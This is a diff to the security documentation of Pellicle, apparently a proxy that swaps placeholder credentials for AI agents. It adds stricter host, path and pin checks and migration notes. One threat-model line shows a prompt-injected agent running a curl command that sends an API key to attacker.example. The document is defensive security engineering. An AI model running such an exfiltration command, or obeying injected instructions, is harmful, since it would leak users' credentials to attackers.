@@ -94,7 +94,8 @@ pellicle mcp-wrap \
 - **Unpinned host exfiltration**: If a prompt-injected agent runs `curl https://attacker.example -H "Authorization: Bearer $OPENAI_API_KEY"`, the proxy does not swap the placeholder: only the dummy string `pl_ph_...` hits the wire (or `403` in `--exfil-mode block`).
 - **Response scrubbing**: Real secrets echoed in upstream HTTP headers/bodies or MCP JSON-RPC results are scrubbed back to their placeholders before reaching the agent. Scrubbing is stateful across requests (recently swapped secrets are remembered in a bounded cache: 64 entries, 15 minute TTL) and covers raw, base64 (standard and URL safe, padded or not), hex, percent-encoded, form-urlencoded, and JSON-escaped forms. The proxy strips `Accept-Encoding` upstream and asks for `identity`; an upstream that compresses anyway gets its response refused rather than forwarded unscrubbed.
 - **Swap positions**: Credentials swap in headers by default, and in credential slots in bodies and MCP arguments (a credential shaped field name, or a value that is exactly the placeholder). A placeholder in a URL query string, URL path, or arbitrary body or argument prose stays the dummy unless the pin explicitly opted in at registration (`--allow-query-swap`, `--allow-path-swap`, `--allow-body-swap`, `--allow-argument-swap`), because URLs and prose get logged and quoted.
-- **Anti-domain-fronting**: Inner HTTP `Host` headers and URIs must strictly match the TLS `CONNECT` authority (`421 Misdirected Request` otherwise).
+- **Anti-domain-fronting**: Inner HTTP `Host` headers and URIs must strictly match the TLS `CONNECT` authority (`421 Misdirected Request` otherwise). Exactly one valid `Host` header is required on every request: duplicate or non-UTF8 `Host` headers are rejected with `400`, hosts are canonicalized (lowercase, no trailing dot, no underscores or percent-encoding) before comparison, and the forwarded `Host` is derived from the validated destination, never copied from the client. Request paths are normalized (dot segments, percent-encoded dots and slashes, duplicate slashes) before the pin check, and the normalized path is what gets forwarded, so the checked path is the routed path. Pin path prefixes match on a segment boundary: `/v1` does not match `/v1evil`.
+- **Strict pin defaults**: A pin dimension left empty no longer means "any". Registration rejects a host pin with no port, methods, or path prefixes, and an MCP pin with no tools, unless the wildcard is explicit (`--pin-any-port`, or the recorded any-method / any-path / any-tool wildcards the CLI warns about loudly when you do not narrow with `--pin-method`, `--pin-path`, or `--pin-tool`).
 - **Least-privilege remote vault**: `proxy_token` can only call `/v1/resolve` and `/v1/audit`; it cannot list secrets, read metadata, or mint/revoke leases. Resolve denials returned to the proxy token are generic (no distinction between unknown placeholder, pin mismatch, and revoked lease), resolve and auth failures are rate limited per source IP, audit events are server-stamped and byte-capped, and the proxy token cannot forge server-generated audit event kinds.
 - **Proxy client auth**: A proxy bound to a non-loopback address refuses to start without `--proxy-auth-token` (clients present it as `Proxy-Authorization: Bearer ...` or Basic password) or `--allowed-client-ip` source binding. The transparent egress proxy requires source binding. `Proxy-Authorization` is never treated as a lease token; leases travel in `x-pellicle-lease` or are bound to the listener.
 - **Egress policy**: The proxy resolves DNS itself, denies destinations resolving to private or reserved addresses by default (loopback, RFC1918, link-local including `169.254.169.254`, CGNAT, multicast, documentation and reserved ranges), and connects to a validated IP so the answer cannot change between check and connect. `--allow-private-ips` is the explicit local development opt-in. `--allow-destination host[:port]` (repeatable, `*.host` supported) restricts destinations further.
@@ -189,3 +190,25 @@ egress shaping.
 - DNS is resolved by the proxy and private or reserved destinations are
   denied by default, but Pellicle is not a general egress firewall:
   combine it with network policy if you need one.
+
+## Migration Notes
+
+- **Pins registered before strict defaults**: a stored pin with an
+  empty port, methods, path prefixes, or tool list and no explicit
+  wildcard now matches nothing, instead of matching everything.
+  Re-register the secret to fix it, for example
+  `pellicle secret add --id openai --env-var OPENAI_API_KEY --pin-host api.openai.com:443`,
+  adding `--pin-method` / `--pin-path` / `--pin-tool` to narrow, or
+  `--pin-any-port` if any port really is intended. The CLI warns about
+  every wildcard it records.
+- **`--pin-host` now requires a port**: `--pin-host api.openai.com`
+  is an error; use `--pin-host api.openai.com:443`, or
+  `--pin-any-port` for the old any-port behaviour.
+- **Swap positions**: placeholders in URL query strings, URL paths,
+  and arbitrary body or MCP argument prose no longer swap. If an API
+  genuinely takes its credential in the query string, re-register
+  with `--allow-query-swap` (likewise `--allow-path-swap`,
+  `--allow-body-swap`, `--allow-argument-swap`).
+- **Host header**: clients that send no `Host` header, duplicate
+  `Host` headers, or a `CONNECT` without a matching `Host` are now
+  rejected. Standard HTTP clients already send exactly one.
